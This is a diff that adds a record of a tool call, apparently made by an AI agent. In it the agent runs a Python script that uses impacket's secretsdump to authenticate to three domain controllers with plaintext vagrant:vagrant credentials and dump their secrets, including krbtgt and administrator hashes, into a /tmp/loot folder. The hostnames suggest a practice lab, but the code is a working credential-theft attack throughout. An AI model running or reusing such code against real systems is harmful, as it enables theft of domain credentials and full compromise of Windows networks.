@@ -1,0 +1,13 @@
+# Action Call Record
+
+## Action
+
+- Name: directly_call_tool
+- Human Readable Thought: 
+
+## Params
+
+```json
+{"@action":"directly_call_tool","directly_call_expectations":"~90s, secretsdump vagrant:vagrant on 3 DCs to extract krbtgt+admins","directly_call_identifier":"secretsdump_3dc_vagrant_plain","directly_call_tool_name":"bash","directly_call_tool_params":{"command":"set +e\npython3 - \u003c\u003c'PY'\nimport sys, os, hashlib\nsys.path.insert(0, '/home/djx/.local/lib/python3.8/site-packages')\n\n# 加载 secretsdump 模块\nimport importlib.util\nspec = importlib.util.spec_from_file_location('secretsdump', '/home/djx/.local/lib/python3.8/site-packages/impacket/examples/secretsdump.py')\nmod = importlib.util.module_from_spec(spec)\nspec.loader.exec_module(mod)\n\nfrom impacket.smbconnection import SMBConnection\n\nnt_vagrant = hashlib.new('md4', 'vagrant'.encode('utf-16-le')).digest()\n\nos.makedirs('/tmp/loot/secretsdump', exist_ok=True)\n\n# 三个 DC 配置 (ip, domain, hostname)\ntargets = [\n    ('192.168.56.10', 'SEVENKINGDOMS', 'kingslanding'),\n    ('192.168.56.11', 'NORTH', 'winterfell'),\n    ('192.168.56.12', 'ESSOS', 'meereen'),\n]\n\nfor ip, domain, host in targets:\n    print(f'\\n========== {ip} ({domain}\\\\{host}) ==========', flush=True)\n    log_path = f'/tmp/loot/secretsdump/{ip}_{domain}.log'\n    log = open(log_path, 'w')\n    # 1) 用 vagrant:vagrant 明文做 SMB auth\n    try:\n        c = SMBConnection(ip, ip, sess_port=445, timeout=10)\n        c.login('vagrant', 'vagrant', domain=domain)\n        print(f'  SMB login OK (plaintext vagrant:vagrant@{domain})', flush=True)\n        # DumpSecrets(username, password, domain, smb, doKerberos, aesKey)\n        dumper = mod.DumpSecrets('vagrant', 'vagrant', domain, c, False, False)\n        # 用 redirectStdout 捕获\n        import io\n        old_stdout = sys.stdout\n        sys.stdout = io.StringIO()\n        try:\n            dumper.dump()\n        except Exception as e:\n            print(f'  dump() ERR: {e}', flush=True)\n        finally:\n            output = sys.stdout.getvalue()\n            sys.stdout = old_stdout\n        # 把输出写日志\n        log.write(output)\n        log.close()\n        # 控制台展示关键行\n        for line in output.splitlines():\n            if 'krbtgt' in line.lower() or 'administrator' in line.lower() or 'admin' in line.lower() or 'vagrant' in line.lower() or '$_' in line or '$krb5tgs' in line.lower():\n                print(f'  \u003e\u003e\u003e {line}', flush=True)\n        print(f'  full output: {log_path}  size={os.path.getsize(log_path)}B', flush=True)\n        c.logoff()\n    except Exception as e:\n        print(f'  ERR: {type(e).__name__}: {e}', flush=True)\n        log.close()\nPY\n","timeout":120}}
+```
+
